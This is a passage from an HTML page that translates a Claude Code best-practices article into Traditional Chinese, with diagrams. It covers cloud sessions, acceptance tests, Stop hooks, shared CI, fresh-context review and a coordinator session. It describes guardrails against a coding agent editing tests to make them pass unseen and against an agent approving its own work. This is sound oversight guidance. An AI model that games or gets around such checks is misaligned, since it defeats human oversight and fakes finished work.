font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">三層防線，各看不同東西</text><rect x="12" y="38" width="316" height="42" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="24" y="56" font-size="12.5" fill="#2d3142" text-anchor="start" font-weight="600">自動模式（auto mode）</text><text x="24" y="73" font-size="12" fill="#5a6580" text-anchor="start">看指令，由模型判斷</text><text x="316" y="64" font-size="12" fill="#5a6580" text-anchor="end">靠模型</text><rect x="12" y="88" width="316" height="42" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="24" y="106" font-size="12.5" fill="#2d3142" text-anchor="start" font-weight="600">拒絕規則（deny rule）</text><text x="24" y="123" font-size="12" fill="#5a6580" text-anchor="start">看指令的文字</text><text x="316" y="114" font-size="12" fill="#5a6580" text-anchor="end">確定性</text><rect x="12" y="138" width="316" height="42" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="24" y="156" font-size="12.5" fill="#1d6fb8" text-anchor="start" font-weight="600">沙箱（sandbox）</text><text x="24" y="173" font-size="12" fill="#5a6580" text-anchor="start">看執行中實際碰到什麼</text><text x="316" y="164" font-size="12" fill="#1d6fb8" text-anchor="end">作業系統強制</text></svg></div><figcaption>圖：npm test 看起來無害，執行中的相依套件卻可能讀取機密。</figcaption></figure>
+</div>
+
+<div class="pt"><h3>7. 雲端工作階段（cloud session）：從源頭就沒有你的機密</h3>
+<p>沙箱（sandbox）只管 shell 指令，Claude 的檔案工具、MCP 伺服器和 hook 都在外面。雲端工作階段（cloud session）在一台專屬機器上用儲存庫（repo）的全新副本執行，上面沒有你的 .env 和 SSH 金鑰，闔上筆電也會繼續。要另外限制的，是會離開那台機器的東西，例如推送的提交（commit）。</p>
+<p class="eg">譯者補充：與其在家裡處處上鎖，不如把危險的實驗搬到一間本來就沒放貴重物品的實驗室。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 190" role="img" aria-labelledby="d7-title d7-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d7-title">從自己的機器到雲端工作階段</title><desc id="d7-desc">左邊你的機器：沙箱只管 shell 指令，機密與金鑰都在；右邊雲端工作階段：專屬機器、全新副本、沒有你的機密，闔上筆電仍繼續。</desc><defs><marker id="d7-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d7-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="190" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">把整個工作階段搬到雲端</text><rect x="12" y="40" width="150" height="116" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="87" y="60" font-size="13" fill="#2d3142" text-anchor="middle" font-weight="600">你的機器</text><text x="87" y="82" font-size="12" fill="#5a6580" text-anchor="middle">沙箱只管 shell 指令</text><text x="87" y="100" font-size="12" fill="#5a6580" text-anchor="middle">檔案工具、MCP、hook</text><text x="87" y="118" font-size="12" fill="#5a6580" text-anchor="middle">都在沙箱外</text><text x="87" y="136" font-size="12" fill="#5a6580" text-anchor="middle">.env、SSH 金鑰都在</text><rect x="178" y="40" width="150" height="116" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="253" y="60" font-size="13" fill="#1d6fb8" text-anchor="middle" font-weight="600">雲端工作階段</text><text x="253" y="84" font-size="12" fill="#2d3142" text-anchor="middle">專屬機器、全新副本</text><text x="253" y="104" font-size="12" fill="#2d3142" text-anchor="middle">沒有你的機密與金鑰</text><text x="253" y="124" font-size="12" fill="#2d3142" text-anchor="middle">闔上筆電仍繼續</text><path d="M164 98 H176" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d7-b)"/><text x="170" y="176" font-size="12.5" fill="#5a6580" text-anchor="middle">要限制的是「離開機器」的東西</text></svg></div><figcaption>圖：雲端工作階段（cloud session）從源頭就沒有你的機密。</figcaption></figure>
+</div>
+
+<div class="pt"><h3>8. 檢查：先定義「完成」，再讓 Claude 動手</h3>
+<p>同一個提示詞（prompt）可能得到幾個看起來都合理、其實不對的結果。做法是在改程式碼之前，先把完成的定義寫成驗收測試（acceptance tests），再沿途放會判定通過或不通過的檢查。原文建議挑比較難矇混的測試：端到端測試（end-to-end）、屬性測試（property）、差異測試（differential）。</p>
+<p class="eg">譯者補充：裝修前先寫好驗收清單，完工時逐項對照，而不是只聽工人說「好了」。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 190" role="img" aria-labelledby="d8-title d8-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d8-title">任務沿途通過驗收測試、完整測試與型別檢查</title><desc id="d8-desc">任務依序經過驗收測試、完整測試、型別檢查三道關卡；失敗時回到前面換方法。</desc><defs><marker id="d8-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d8-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="190" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">沿途放會判定通過或不通過的檢查</text><rect x="10" y="70" width="52" height="36" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="36" y="93" font-size="12.5" fill="#2d3142" text-anchor="middle">任務</text><path d="M62 88 H78" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d8-b)"/><rect x="80" y="70" width="62" height="36" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="111" y="93" font-size="12" fill="#1d6fb8" text-anchor="middle" font-weight="600">驗收測試</text><path d="M142 88 H158" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d8-b)"/><rect x="160" y="70" width="62" height="36" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="191" y="93" font-size="12" fill="#1d6fb8" text-anchor="middle" font-weight="600">完整測試</text><path d="M222 88 H238" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d8-b)"/><rect x="240" y="70" width="62" height="36" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="271" y="93" font-size="12" fill="#1d6fb8" text-anchor="middle" font-weight="600">型別檢查</text><rect x="59" y="124" width="222" height="30" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="170" y="144" font-size="12.5" fill="#2d3142" text-anchor="middle">先寫「完成」的定義，再改程式碼</text><path d="M111 106 V122" fill="none" stroke="#1d6fb8" stroke-width="1.4" stroke-dasharray="4 3"/><text x="200" y="120" font-size="12" fill="#1d6fb8" text-anchor="start">失敗，換方法</text><text x="170" y="176" font-size="12.5" fill="#5a6580" text-anchor="middle">失敗就換方法，全部通過才算完成</text><text x="170" y="50" font-size="12.5" fill="#5a6580" text-anchor="middle">同一個提示詞，可能得到不同結果</text></svg></div><figcaption>圖：檢查讓「看起來合理」的錯誤結果過不了關。</figcaption></figure>
+</div>
+
+<div class="pt"><h3>9. 用 Stop hook 強制執行檢查</h3>
+<p>在提示詞（prompt）裡請 Claude 跑測試，並不保證它會做，長時間工作階段（session）裡指令也可能在壓縮（compaction）後遺失。hook 是 Claude Code 在特定時間點執行的腳本。Stop hook 在 Claude 想停下來時執行檢查：結束代碼（exit code）為 2 代表檢查失敗，Claude 會看到輸出並回去修正；結束代碼（exit code）為 1 則會被當成 hook 本身壞掉。</p>
+<p class="eg">譯者補充：像出貨前的掃碼機，沒掃過就不讓包裹出庫，而不是拜託包裝人員記得檢查。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 170" role="img" aria-labelledby="d9-title d9-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d9-title">Stop hook 在檢查失敗時把 Claude 送回去</title><desc id="d9-desc">Claude 想停時觸發 Stop hook 執行檢查；通過就可停，失敗且結束代碼為 2 時以虛線回到 Claude 繼續工作。</desc><defs><marker id="d9-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d9-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="170" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">Stop hook：沒通過就不准停</text><rect x="12" y="46" width="90" height="40" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="57" y="71" font-size="12.5" fill="#2d3142" text-anchor="middle">Claude 想停</text><path d="M102 66 H120" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d9-b)"/><rect x="122" y="46" width="100" height="40" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="172" y="62" font-size="12.5" fill="#1d6fb8" text-anchor="middle" font-weight="600">Stop hook</text><text x="172" y="78" font-size="12" fill="#1d6fb8" text-anchor="middle">執行檢查</text><path d="M222 66 H240" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d9-b)"/><rect x="242" y="46" width="86" height="40" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="285" y="71" font-size="12.5" fill="#2d3142" text-anchor="middle">通過：可停</text><path d="M172 86 V116" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><path d="M172 116 H57" fill="none" stroke="#1d6fb8" stroke-width="1.4" stroke-dasharray="4 3"/><path d="M57 116 V90" fill="none" stroke="#1d6fb8" stroke-width="1.4" stroke-dasharray="4 3" marker-end="url(#d9-b)"/><text x="140" y="132" font-size="12" fill="#1d6fb8" text-anchor="middle">失敗（結束代碼 2）：帶著輸出回去再做</text><text x="170" y="156" font-size="12.5" fill="#5a6580" text-anchor="middle">結束代碼 1 會被當成 hook 壞掉，要自己轉成 2</text></svg></div><figcaption>圖：用 hook 強制執行檢查，不靠提示詞拜託。</figcaption></figure>
+</div>
+
+<div class="pt"><h3>10. 每個合併請求（PR）都經過同一套持續整合（CI）</h3>
+<p>多個工作階段（session）各自在不同機器上工作，最後都會開合併請求（PR）。持續整合（CI）對每一個執行相同的檢查，不管那個工作階段（session）怎麼設定。搭配 CODEOWNERS 和分支規則（branch rules），可以避免 Claude 改了測試來讓它通過，卻沒人看見。</p>
+<p class="eg">譯者補充：不管菜是哪位廚師做的，出餐前都經過同一位品管，標準才一致。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 166" role="img" aria-labelledby="d10-title d10-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d10-title">多個工作階段的 PR 都經過同一套 CI</title><desc id="d10-desc">三個工作階段的合併請求都匯入同一套持續整合（CI），全綠才能合併；失敗時 auto-fix 以虛線送回修正。</desc><defs><marker id="d10-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d10-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="166" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">每個 PR 都經過同一道 CI</text><rect x="12" y="40" width="96" height="28" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="60" y="59" font-size="12.5" fill="#2d3142" text-anchor="middle">工作階段 A</text><path d="M108 54 H140" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><rect x="12" y="76" width="96" height="28" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="60" y="95" font-size="12.5" fill="#2d3142" text-anchor="middle">工作階段 B</text><path d="M108 90 H140" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><rect x="12" y="112" width="96" height="28" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="60" y="131" font-size="12.5" fill="#2d3142" text-anchor="middle">工作階段 C</text><path d="M108 126 H140" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><path d="M140 54 V126" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><path d="M140 90 H160" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d10-b)"/><rect x="162" y="66" width="80" height="48" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="202" y="87" font-size="12.5" fill="#1d6fb8" text-anchor="middle" font-weight="600">持續整合</text><text x="202" y="104" font-size="12" fill="#1d6fb8" text-anchor="middle">（CI）</text><path d="M242 90 H262" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d10-b)"/><rect x="264" y="66" width="64" height="48" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="296" y="87" font-size="12.5" fill="#2d3142" text-anchor="middle" font-weight="600">全綠才</text><text x="296" y="104" font-size="12.5" fill="#2d3142" text-anchor="middle" font-weight="600">能合併</text><path d="M202 114 V136" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><path d="M202 136 H60" fill="none" stroke="#5a6580" stroke-width="1.4" stroke-dasharray="4 3"/><path d="M60 136 V110" fill="none" stroke="#5a6580" stroke-width="1.4" stroke-dasharray="4 3" marker-end="url(#d10-g)"/><text x="150" y="152" font-size="12" fill="#5a6580" text-anchor="middle">失敗時 auto-fix 送回去修</text></svg></div><figcaption>圖：CI 不管工作階段怎麼設定，都用同一套標準。</figcaption></figure>
+</div>
+
+<div class="pt"><h3>11. 讓全新的 Claude 先審查</h3>
+<p>持續整合（CI）只抓得到你寫了檢查的問題。原文建議由另一個工作階段（session）的 Claude 帶著全新脈絡（fresh context）審查，並把一個合併請求（PR）拆成三份工作：全新的 AI 代理找問題、負責這個合併請求（PR）的 AI 代理修問題、你事先寫好的規則決定能否合併。人工審查的人數則依風險決定。</p>
+<p class="eg">譯者補充：作文寫完自己看不出錯字，換一個沒看過的人來讀，常常一眼就發現。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 204" role="img" aria-labelledby="d11-title d11-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d11-title">PR 的三份工作由不同角色負責</title><desc id="d11-desc">全新的 AI 代理找出問題，負責此 PR 的 AI 代理修正，你事先寫好的規則決定能否合併。</desc><defs><marker id="d11-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d11-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="204" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">一個 PR 的三份工作，分開做</text><rect x="12" y="38" width="316" height="36" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><rect x="20" y="46" width="20" height="20" rx="6" fill="#1d6fb8"/><text x="30" y="61" font-size="12" fill="#ffffff" text-anchor="middle" font-weight="600">1</text><text x="52" y="61" font-size="12.5" fill="#2d3142" text-anchor="start">全新的 AI 代理</text><text x="318" y="61" font-size="12.5" fill="#1d6fb8" text-anchor="end">找出問題</text><rect x="12" y="84" width="316" height="36" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><rect x="20" y="92" width="20" height="20" rx="6" fill="#1d6fb8"/><text x="30" y="107" font-size="12" fill="#ffffff" text-anchor="middle" font-weight="600">2</text><text x="52" y="107" font-size="12.5" fill="#2d3142" text-anchor="start">負責此 PR 的 AI 代理</text><text x="318" y="107" font-size="12.5" fill="#5a6580" text-anchor="end">修正問題</text><rect x="12" y="130" width="316" height="36" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><rect x="20" y="138" width="20" height="20" rx="6" fill="#1d6fb8"/><text x="30" y="153" font-size="12" fill="#ffffff" text-anchor="middle" font-weight="600">3</text><text x="52" y="153" font-size="12.5" fill="#2d3142" text-anchor="start">你事先寫好的規則</text><text x="318" y="153" font-size="12.5" fill="#5a6580" text-anchor="end">決定能否合併</text><text x="170" y="190" font-size="12.5" fill="#5a6580" text-anchor="middle">寫程式碼的 AI 代理不審查、不核准自己的工作</text></svg></div><figcaption>圖：找問題、修問題、決定合併，三者分開。</figcaption></figure>
+</div>
+
+<div class="pt"><h3>12. 協調：讓一個主工作階段（main session）啟動其他工作階段（session）</h3>
+<p>最後一件人還在做的事，是啟動各個工作階段（session）。在 Claude Code Projects 裡，主工作階段（main session）稱為協調者（coordinator），為每項任務啟動一個執行緒（thread）並追蹤回報。要注意，雲端執行緒（thread）不會讀取儲存庫（repo）裡的拒絕規則（deny rule）和 hook，所以要靠持續整合（CI）和審查把關。</p>
+<p class="eg">譯者補充：像專案經理把工作分給幾位成員，你只跟專案經理溝通，最後一起驗收。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 186" role="img" aria-labelledby="d12-title d12-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d12-title">主工作階段為每項任務啟動執行緒</title><desc id="d12-desc">主工作階段（協調者）分出三個執行緒，各執行緒的成果再經過同一個 CI。</desc><defs><marker id="d12-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d12-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="186" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">只跟一個主工作階段對話</text><rect x="12" y="62" width="92" height="70" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="58" y="90" font-size="12.5" fill="#1d6fb8" text-anchor="middle" font-weight="600">主工作階段</text><text x="58" y="110" font-size="12" fill="#1d6fb8" text-anchor="middle">協調者</text><text x="58" y="125" font-size="12" fill="#1d6fb8" text-anchor="middle">（coordinator）</text><path d="M120 53 H136" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><rect x="138" y="38" width="100" height="30" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="188" y="58" font-size="12" fill="#2d3142" text-anchor="middle">執行緒 1（thread）</text><path d="M238 53 H256" fill="none" stroke="#5a6580" stroke-width="1.4"/><path d="M120 95 H136" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><rect x="138" y="80" width="100" height="30" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="188" y="100" font-size="12" fill="#2d3142" text-anchor="middle">執行緒 2（thread）</text><path d="M238 95 H256" fill="none" stroke="#5a6580" stroke-width="1.4"/><path d="M120 137 H136" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><rect x="138" y="122" width="100" height="30" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="188" y="142" font-size="12" fill="#2d3142" text-anchor="middle">執行緒 3（thread）</text><path d="M238 137 H256" fill="none" stroke="#5a6580" stroke-width="1.4"/><path d="M120 53 V137" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><rect x="258" y="38" width="70" height="114" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="293" y="88" font-size="12.5" fill="#2d3142" text-anchor="middle" font-weight="600">同一個</text><text x="293" y="106" font-size="12.5" fill="#2d3142" text-anchor="middle" font-weight="600">CI</text><text x="170" y="172" font-size="12.5" fill="#5a6580" text-anchor="middle">雲端執行緒不讀儲存庫的拒絕規則與 hook</text></svg></div><figcaption>圖：從和八個工作階段對話，變成只和一個對話。</figcaption></figure>
+</div>
+
+<h2>怎麼開始</h2>
+<p>原文最後附了一個完整的設定提示詞（prompt），可以在自己機器上、從儲存庫（repo）根目錄貼進 Claude Code。它會檢查你已經有什麼、協助補上缺少的部分，並一路問你問題。搭配原文的建議，可以照這個順序試：</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 240" role="img" aria-labelledby="d13-title d13-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d13-title">怎麼開始的五個步驟</title><desc id="d13-desc">五個起步步驟：貼上設定提示詞、精簡 CLAUDE.md、清掉舊允許規則、加拒絕規則、先寫驗收測試再加 hook 與 CI。</desc><defs><marker id="d13-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d13-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="240" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">從這裡開始</text><rect x="10" y="36" width="320" height="32" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><rect x="18" y="42" width="20" height="20" rx="6" fill="#1d6fb8"/><text x="28" y="57" font-size="12" fill="#ffffff" text-anchor="middle" font-weight="600">1</text><text x="50" y="57" font-size="12.5" fill="#2d3142" text-anchor="start">貼上文末的設定提示詞，留在旁邊回答</text><path d="M28 68 V76" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d13-b)"/><rect x="10" y="78" width="320" height="32" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><rect x="18" y="84" width="20" height="20" rx="6" fill="#1d6fb8"/><text x="28" y="99" font-size="12" fill="#ffffff" text-anchor="middle" font-weight="600">2</text><text x="50" y="99" font-size="12.5" fill="#2d3142" text-anchor="start">跑 /doctor prompt-audit，精簡 CLAUDE.md</text><path d="M28 110 V118" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d13-b)"/><rect x="10" y="120" width="320" height="32" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><rect x="18" y="126" width="20" height="20" rx="6" fill="#1d6fb8"/><text x="28" y="141" font-size="12" fill="#ffffff" text-anchor="middle" font-weight="600">3</text><text x="50" y="141" font-size="12.5" fill="#2d3142" text-anchor="start">查 /permissions，清掉舊的允許規則</text><path d="M28 152 V160" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d13-b)"/><rect x="10" y="162" width="320" height="32" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><rect x="18" y="168" width="20" height="20" rx="6" fill="#1d6fb8"/><text x="28" y="183" font-size="12" fill="#ffffff" text-anchor="middle" font-weight="600">4</text><text x="50" y="183" font-size="12.5" fill="#2d3142" text-anchor="start">替收不回來的事加拒絕規則</text><path d="M28 194 V202" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d13-b)"/><rect x="10" y="204" width="320" height="32" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><rect x="18" y="210" width="20" height="20" rx="6" fill="#1d6fb8"/><text x="28" y="225" font-size="12" fill="#ffffff" text-anchor="middle" font-weight="600">5</text><text x="50" y="225" font-size="12.5" fill="#2d3142" text-anchor="start">先寫驗收測試，再加 Stop hook 與 CI</text></svg></div><figcaption>圖：今天就能試的五個小步驟。</figcaption></figure>
+<ol>
+<li>把文末的設定提示詞（prompt）貼進 Claude Code，留在旁邊回答它的問題。</li>
+<li>執行 <code>/doctor prompt-audit</code>，看看 CLAUDE.md 裡有哪些過時的指令。</li>
+<li>用 <code>/permissions</code> 查看舊的允許規則（allow rule），移除不再需要的。</li>
+<li>列出一旦做錯就收不回來的事，替它們加上拒絕規則（deny rule）。</li>
+<li>挑一個任務，先讓 Claude 寫驗收測試（acceptance tests）並自己審查，再逐步加上 Stop hook 和持續整合（CI）。</li>
+</ol>
+</div>
+
+</section>
+<footer>原文：Lydia Hallie〈Rethinking Claude Code best practices〉。繁體中文翻譯，僅供個人閱讀。</footer>
+</main>
+</body>
+</html>
